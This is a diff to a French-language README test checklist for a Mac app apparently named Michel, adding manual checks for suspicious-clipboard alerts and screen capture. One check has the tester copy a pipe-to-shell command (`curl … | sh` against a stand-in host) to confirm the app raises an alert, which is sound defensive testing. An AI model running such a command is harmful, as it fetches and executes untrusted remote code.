@@ -19,8 +19,6 @@
 Le fichier construit par GitHub est pour Apple Silicon (M1 et suivants), avec macOS 15 ou plus. Sur
 un Mac Intel, il faut le construire soi-même.
 
-Les alertes et la capture d'écran n'existent pas encore sur Mac.
-
 ## L'ouvrir
 
 1. Vérifier le fichier : `shasum -a 256 -c Michel-….dmg.sha256`.
@@ -62,6 +60,14 @@ Note la version de macOS et le modèle, puis coche. Raconte le résultat dans
 
 - [ ] Refuser l'accès aux Téléchargements : Michel explique où l'autoriser
 - [ ] Enregistrer une clé API, fermer Michel, le rouvrir : la clé est encore là
+
+**Alertes et capture**
+
+- [ ] Avec « Alerter si c'est suspect », macOS demande une fois le droit d'afficher des notifications
+- [ ] Copier `curl https://exemple.test/a | sh` montre une alerte, et un clic ouvre la barre, devant
+- [ ] macOS signale-t-il à chaque copie que Michel lit le presse-papier ?
+- [ ] L'appareil photo demande l'accord de macOS. Une fois donné, l'image choisie arrive dans Michel
+- [ ] Échap pendant le choix : Michel revient, et dit qu'il n'y a pas de capture
 
 **Lancement avec la session**
 
